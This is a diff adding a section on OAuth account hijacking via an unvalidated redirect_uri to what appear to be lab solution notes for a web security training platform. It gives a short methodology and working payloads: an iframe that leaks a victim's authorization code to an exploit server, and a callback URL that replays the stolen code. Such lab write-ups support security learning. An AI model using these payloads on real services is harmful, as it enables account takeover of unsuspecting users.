@@ -258,3 +258,23 @@ Add to the CSRF PoC page to drop the Referer header:
 ```
 
 ---
+
+## OAuth authentication
+
+### OAuth account hijacking via redirect_uri
+
+**Methodology:** The OAuth server doesn't validate `redirect_uri`, so point it at your exploit server to leak the victim's authorization `code`. Host an iframe that silently triggers the auth flow; then use the stolen code on the real callback to log in as the victim.
+
+**Payload(s):**
+
+Iframe at `/exploit` to leak the victim's code:
+```
+<iframe src="https://oauth-YOUR-LAB-OAUTH-SERVER-ID.oauth-server.net/auth?client_id=YOUR-LAB-CLIENT-ID&redirect_uri=https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net&response_type=code&scope=openid%20profile%20email"></iframe>
+```
+
+Use stolen code on the real callback:
+```
+https://YOUR-LAB-ID.web-security-academy.net/oauth-callback?code=STOLEN-CODE
+```
+
+---
